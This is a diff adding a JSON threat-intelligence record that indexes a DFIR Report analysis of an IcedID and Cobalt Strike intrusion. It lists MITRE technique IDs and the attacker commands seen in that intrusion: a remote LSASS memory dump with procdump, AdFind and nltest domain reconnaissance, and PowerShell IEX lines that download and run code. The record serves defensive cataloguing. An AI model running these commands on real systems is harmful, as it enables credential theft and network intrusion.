@@ -1,0 +1,203 @@
+{
+ "id": "2021-07-19-dfir-report-icedid-and-cobalt-strike-vs-antivirus",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "IcedID and Cobalt Strike vs Antivirus",
+ "url": "https://thedfirreport.com/2021/07/19/icedid-and-cobalt-strike-vs-antivirus/",
+ "published": "2021-07-19",
+ "summary": "Intro Although IcedID was originally discovered back in 2017, it did not gain in popularity until the latter half of 2020. We have now analyzed a couple ransomware cases in 2021 (Sodinokibi & Conti) that used IcedID as the initial foothold into the environment. In June, we saw another threat actor utilize IcedID to download […]",
+ "techniques": [
+  "T1569.002",
+  "T1566.001",
+  "T1204.002",
+  "T1218",
+  "T1047",
+  "T1059",
+  "T1059.001",
+  "T1059.003",
+  "T1543.003",
+  "T1548.002",
+  "T1003",
+  "T1082",
+  "T1518.001",
+  "T1482",
+  "T1135",
+  "T1021.002",
+  "T1570",
+  "T1071"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C wmic /node:\"servername.domainname\" process call create \"C:\\PerfLogs\\procdump.exe -accepteula -ma lsass C:\\PerfLogs\\lsass.dmp\"",
+   "program": "cmd.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "WMIC /Node:localhost /Namespace:\\\\root\\SecurityCenter2 Path AntiVirusProduct Get * /Format:List",
+   "program": "wmic.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "ipconfig /all systeminfo",
+   "program": "ipconfig.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net config workstation",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view /all /domain nltest /domain_trusts /all_trusts",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C nltest /dclist:DOMAIN.local",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C nltest /domain_trusts /all_trusts",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C C:\\Windows\\Temp\\adf\\adf.bat",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=person)\"",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=organizationalUnit)\"",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"objectcategory=computer\"",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -sc trustdmp",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -subnets -f (objectCategory=subnet)",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=group)\"",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -gcb -sc trustdmp",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net group \"domain Admins\" /domain",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net group \"Enterprise Admins\" /domain",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C ping WORKSTATION",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net view \\\\WORKSTATION /all",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net view \\\\DOMAINCONTROLLER /all",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:38102/'); Get-DomainComputer -Properties dnshostname",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:35452/'); Get-DomainComputer -OperatingSystem *server* -Properties dnshostname",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:61999/'); Get-DomainComputer -Properties dnshostname -Ping.",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:34025/'); Invoke-ShareFinder -Ping -CheckShareAccess -Verbose | Out-File -Encoding ascii C:\\ProgramData\\shar.txt",
+   "section": "Discovery"
+  }
+ ]
+}
